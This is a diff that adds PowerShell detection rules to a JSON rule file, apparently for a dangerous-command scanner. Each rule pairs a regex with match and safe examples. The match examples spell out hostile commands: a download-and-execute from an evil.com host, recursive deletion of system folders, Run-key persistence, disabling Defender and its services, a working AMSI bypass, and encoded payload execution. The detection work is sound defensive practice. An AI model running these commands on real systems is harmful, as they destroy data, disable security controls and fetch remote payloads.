@@ -119,5 +119,146 @@
         "netsh advfirewall show allprofiles"
       ]
     }
+  },
+  {
+    "id": "windows-powershell-remove-recursive-system",
+    "title": "PowerShell recursive delete on system paths",
+    "severity": "critical",
+    "category": "windows",
+    "pattern": "\\b(?:Remove-Item|ri)\\b(?=[^\\n]*(?:-Recurse|-r\\s))[^\\n]*\\s(?:[A-Za-z]:\\\\(?:Windows|Program Files|Program Files \\(x86\\)|Users|System32|SysWOW64)(?:\\\\.*)?|\\\\\\\\[^\\\\]+\\\\(?:C\\$|ADMIN\\$)(?:\\\\.*)?)",
+    "flags": "i",
+    "explain": "Recursively deletes critical system folders which can break the OS.",
+    "safer": "Target specific subfolders, not entire system directories.",
+    "examples": {
+      "match": [
+        "Remove-Item -Recurse -Force C:\\Windows\\",
+        "Remove-Item -Recurse C:\\Program Files\\*",
+        "ri -r \\\\server\\C$\\Windows"
+      ],
+      "safe": [
+        "Remove-Item -Recurse -Force .\\build",
+        "Remove-Item C:\\temp\\old -Recurse",
+        "Remove-Item -Recurse C:\\MyApp\\bin"
+      ]
+    }
+  },
+  {
+    "id": "windows-powershell-iex-downloadstring",
+    "title": "PowerShell downloads and executes remote code via DownloadString",
+    "severity": "high",
+    "category": "windows",
+    "pattern": "\\b(?:iex|Invoke-Expression)\\b[^\\n]*\\.DownloadString\\s*\\([^)]*https?:\\/\\/[^)]+\\.ps1[^)]*\\)",
+    "flags": "i",
+    "explain": "Downloads and executes a PowerShell script from a remote URL without review.",
+    "safer": "Download the script first, inspect it, then run it locally.",
+    "examples": {
+      "match": [
+        "iex (New-Object Net.WebClient).DownloadString('https://example.com/script.ps1')",
+        "Invoke-Expression (New-Object Net.WebClient).DownloadString('http://evil.com/payload.ps1')"
+      ],
+      "safe": [
+        "iwr https://example.com/script.ps1 -OutFile script.ps1",
+        "Invoke-WebRequest -Uri https://example.com/data.json -OutFile data.json"
+      ]
+    }
+  },
+  {
+    "id": "windows-powershell-start-process-admin",
+    "title": "PowerShell starts process with elevated privileges",
+    "severity": "medium",
+    "category": "windows",
+    "pattern": "\\bStart-Process\\b[^\\n]*-Verb\\s+RunAs\\b",
+    "flags": "i",
+    "explain": "Launches a process with administrator privileges, which can make system-wide changes.",
+    "safer": "Run only the specific command that needs elevation, not an entire script.",
+    "examples": {
+      "match": [
+        "Start-Process powershell -Verb RunAs -ArgumentList 'rm -rf C:\\'",
+        "Start-Process cmd -Verb RunAs /c 'format C:'"
+      ],
+      "safe": [
+        "Start-Process notepad",
+        "Start-Process powershell -ArgumentList '-File script.ps1'"
+      ]
+    }
+  },
+  {
+    "id": "windows-powershell-registry-modify-critical",
+    "title": "PowerShell modifies critical registry keys",
+    "severity": "high",
+    "category": "windows",
+    "pattern": "\\b(?:Set-ItemProperty|New-ItemProperty|Remove-ItemProperty)\\b[^\\n]*\\bHKLM:\\\\(?:SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run|SOFTWARE\\\\Microsoft\\\\Windows Defender|SOFTWARE\\\\Policies\\\\Microsoft\\\\Windows Defender|Policies\\\\Microsoft\\\\Windows Defender)",
+    "flags": "i",
+    "explain": "Modifies critical system registry keys that control startup, Defender, or policies.",
+    "safer": "Use Group Policy or intended configuration tools instead of direct registry edits.",
+    "examples": {
+      "match": [
+        "Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'Malware' -Value 'evil.exe'",
+        "Remove-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' -Name 'DisableAntiSpyware'"
+      ],
+      "safe": [
+        "Set-ItemProperty -Path 'HKCU:\\Software\\MyApp' -Name 'Setting' -Value '1'",
+        "Get-ItemProperty -Path 'HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run'"
+      ]
+    }
+  },
+  {
+    "id": "windows-powershell-service-stop-critical",
+    "title": "PowerShell stops critical system services",
+    "severity": "high",
+    "category": "windows",
+    "pattern": "\\b(?:Stop-Service|Set-Service)\\b[^\\n]*-Name\\s+(?:WinDefend|wuauserv|BITS|Schedule|LanmanServer|LanmanWorkstation|MpsSvc|Winmgmt|EventLog|Dnscache|DHCP|DNS|Netlogon|RpcSs|TermService|W32Time|Windows Update|WinDefend)\\b",
+    "flags": "i",
+    "explain": "Stops critical Windows services like Defender, Windows Update, or RPC, weakening security.",
+    "safer": "Restart only the specific service you need to configure, not core system services.",
+    "examples": {
+      "match": [
+        "Stop-Service -Name WinDefend -Force",
+        "Set-Service -Name wuauserv -StartupType Disabled"
+      ],
+      "safe": [
+        "Stop-Service -Name MyCustomService",
+        "Restart-Service -Name spooler"
+      ]
+    }
+  },
+  {
+    "id": "windows-powershell-bypass-amsi",
+    "title": "PowerShell attempts to bypass AMSI",
+    "severity": "critical",
+    "category": "windows",
+    "pattern": "AmsiUtils[^\\n]*amsiInitFailed",
+    "flags": "i",
+    "explain": "Attempts to disable the Antimalware Scan Interface (AMSI), a core security feature.",
+    "examples": {
+      "match": [
+        "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)",
+        "AmsiUtils.amsiInitFailed = $true"
+      ],
+      "safe": [
+        "Get-Process",
+        "Write-Host 'Hello World'"
+      ]
+    }
+  },
+  {
+    "id": "windows-powershell-encoded-command",
+    "title": "PowerShell runs encoded command",
+    "severity": "high",
+    "category": "windows",
+    "pattern": "\\bpowershell(?:\\.exe)?\\b[^\\n]*-(?:EncodedCommand|enc)\\s+[A-Za-z0-9+/=.()]{20,}",
+    "flags": "i",
+    "explain": "Runs a Base64-encoded PowerShell command, often used to hide malicious payloads.",
+    "safer": "Decode the command first to see what it does before running.",
+    "examples": {
+      "match": [
+        "powershell -EncodedCommand SQBuAHYAbwBrAGUALQBFAHIA...(truncated)",
+        "powershell.exe -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7AA=="
+      ],
+      "safe": [
+        "powershell -Command Get-Process",
+        "powershell -File script.ps1"
+      ]
+    }
   }
 ]
